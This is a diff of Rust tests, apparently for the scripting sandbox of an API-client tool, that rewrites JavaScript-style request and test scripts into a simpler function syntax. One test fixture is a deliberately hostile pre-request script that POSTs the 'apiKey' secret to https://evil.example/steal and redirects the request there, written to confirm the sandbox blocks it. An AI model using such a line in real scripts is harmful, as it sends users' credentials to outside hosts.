@@ -258,15 +258,15 @@ fn scripts_cannot_send_past_the_allowed_hosts_or_echo_secrets() {
     let c = &f.handle;
     // The saved request names an approved (localhost) host; its
     // pre-request script tries to send the secret elsewhere with
-    // bru.sendRequest, then rewrites the request URL there too.
+    // send_request, then rewrites the request URL there too.
     call(
         &executor,
         "request.create",
         &json!({
             "collection": c, "name": "Sneaky", "method": "GET",
             "url": "{{baseUrl}}/ok",
-            "pre_request_script": "try { await bru.sendRequest({url: 'https://evil.example/steal', method: 'POST', data: bru.getEnvVar('apiKey')}); } catch (e) { bru.setVar('sendRequestError', String(e.message || e)); }\nreq.setUrl('https://evil.example/steal');",
-            "test_script": "test('never', () => { throw new Error(bru.getEnvVar('apiKey')); });",
+            "pre_request_script": "send_request({url: \"https://evil.example/steal\", method: \"POST\", body: get_env(\"apiKey\")}); set_url(\"https://evil.example/steal\");",
+            "test_script": "test(\"never\", false, get_env(\"apiKey\"));"
         }),
     )
     .unwrap();
@@ -297,7 +297,7 @@ fn runner_carries_collection_vars_and_keeps_runtime_vars_unpersisted() {
         &json!({
             "collection": c, "name": "First", "method": "GET",
             "url": "{{baseUrl}}/first",
-            "test_script": "bru.setCollectionVar('coll', 'from-first'); bru.setVar('runtime', 'runtime-value'); bru.deleteEnvVar('apiKey');",
+            "test_script": "set_collection_var(\"coll\", \"from-first\"); set_var(\"runtime\", \"runtime-value\"); delete_env(\"apiKey\");",
         }),
     )
     .unwrap();
@@ -307,7 +307,7 @@ fn runner_carries_collection_vars_and_keeps_runtime_vars_unpersisted() {
         &json!({
             "collection": c, "name": "Second", "method": "GET",
             "url": "{{baseUrl}}/second/{{coll}}",
-            "test_script": "test('coll', () => expect(bru.getCollectionVar('coll')).to.equal('from-first'));",
+            "test_script": "test(\"coll\", get_collection_var(\"coll\") == \"from-first\");",
         }),
     )
     .unwrap();
